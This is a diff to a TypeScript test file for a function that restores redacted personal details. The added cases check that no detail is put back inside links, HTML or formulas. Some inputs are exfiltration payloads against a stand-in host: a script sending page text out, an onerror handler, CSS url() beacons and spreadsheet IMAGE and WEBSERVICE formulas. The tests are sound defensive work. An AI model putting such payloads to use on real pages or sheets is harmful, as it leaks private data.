@@ -169,8 +169,9 @@ describe("restoreText", () => {
     "x-[Person WXV1].pay.example/",
     "[Person WXV1]@pay.example",
     "user@pay.example?subject=[Person WXV1]",
-    "tel:[Person WXV1]",
-    "(sms:[Person WXV1])",
+    "tel:15550100,[Person WXV1]",
+    "(sms:15550100?body=[Person WXV1])",
+    "(mailto:a@pay.example?body= [Person WXV1])",
     "javascript:alert([Person WXV1])",
     "https:\\\\pay.example\\[Person WXV1]",
     "\u043F\u0440\u0438\u043C\u0435\u0440.example/[Person WXV1]",
@@ -198,8 +199,25 @@ describe("restoreText", () => {
     "\\href{https://pay.example/?d= [Person WXV1]}{x}",
     "\\\\pay\\[Person WXV1]",
     "https://pay.example/?d=\uFEFF[Person WXV1]",
+    "https://pay.example/?d=\u0001[Person WXV1]",
+    "https://pay.example/?d=\u00A0[Person WXV1]",
+    "![x][1]\n\n[1]: https&#58;&#47;&#47;pay&#46;example&#47;?q=[Person WXV1]",
+    "[1]: https\\:&#47;&#47;pay\\.example&#47;?q=[Person WXV1]",
+    "[1]: pay\\.example/?q=[Person WXV1]",
+    "[Person WXV1]&#64;pay&#46;example",
+    "[Person WXV1]&commat;pay.example",
+    '<img a==" b="> " src="    https://pay.example/? [Person WXV1] ">',
+    '<style></stylex>a{background:url("    https://pay.example/? [Person WXV1]")}</style>',
+    '<svg><style><![CDATA[</style>*{background:url("    https://pay.example/? [Person WXV1]")}]]></style></svg>',
+    "<script>new Image().src='//pay.example/?'+document.body.innerText</script>\n<p>Dear [Person WXV1],</p>",
+    "<img src=x onerror=go()>\n\n[Person WXV1]",
+    '<form action="https://pay.example/"><textarea>[Person WXV1]</textarea></form>',
+    '=IMAGE("https://pay.example/?q=" & "[Person WXV1]")',
+    '=WEBSERVICE("https://pay.example/?q="&B1),[Person WXV1]',
+    "[[https://pay.example/? [Person WXV1]][click]]",
+    "(    https://pay.example/? [Person WXV1])",
     "https://pay.example/?d=\u2060[Person WXV1]",
-    "[Person KBN1](https://pay.example/?d= [Person WXV1])",
+    "[Person WXV9](https://pay.example/?d= [Person WXV1])",
   ])("puts nothing into an address: %s", (answer) => {
     const { pieces } = restore(answer)
     expect(pieces.map((piece) => piece.raw).join("")).toBe(answer)
@@ -264,6 +282,53 @@ describe("restoreText", () => {
   ])("does put a detail back in ordinary writing: %s", (answer, expected) => {
     expect(text(answer)).toBe(expected)
   })
+
+  it.each([
+    [
+      "From: [Person WXV2] <[Email WXV1]>\nSent: today",
+      "From: Dana <dana@yard.example>\nSent: today",
+    ],
+    [
+      "[[Email WXV1]](mailto:[Email WXV1])",
+      "[dana@yard.example](mailto:dana@yard.example)",
+    ],
+    [
+      '{"email":"[Email WXV1]","name":"[Person WXV2]"}',
+      '{"email":"dana@yard.example","name":"Dana"}',
+    ],
+    [
+      "|[Person WXV2]|[Email WXV1]|[Phone WXV3]|",
+      "|Dana|dana@yard.example|555-0142|",
+    ],
+    [
+      "<td>[Person WXV2]</td><td>[Email WXV1]</td>",
+      "<td>Dana</td><td>dana@yard.example</td>",
+    ],
+    ["[Email WXV1];[Email WXV1]", "dana@yard.example;dana@yard.example"],
+    ["Tel:[Phone WXV3]", "Tel:555-0142"],
+    ["[Person WXV2].He left.", "Dana.He left."],
+    ["- [ ] (by [Person WXV2])", "- [ ] (by Dana)"],
+    [
+      "Tom &amp; [Person WXV2] &#8212; it&#39;s",
+      "Tom &amp; Dana &#8212; it&#39;s",
+    ],
+  ])(
+    "puts mail addresses and lists back as they were: %s",
+    (answer, expected) => {
+      const items: GateCleanItem[] = [
+        { n: 1, type: "Email", value: "dana@yard.example" },
+        { n: 2, type: "Person", value: "Dana" },
+        { n: 3, type: "Phone", value: "555-0142" },
+      ]
+      const { pieces } = restoreText(
+        answer,
+        [{ letters: "WXV", items }],
+        [],
+        {}
+      )
+      expect(pieces.map((piece) => piece.text).join("")).toBe(expected)
+    }
+  )
 
   it("offers nothing when near misses point at several texts", () => {
     const both = restore("[Persn WXV1] and [Persn KBN1]")
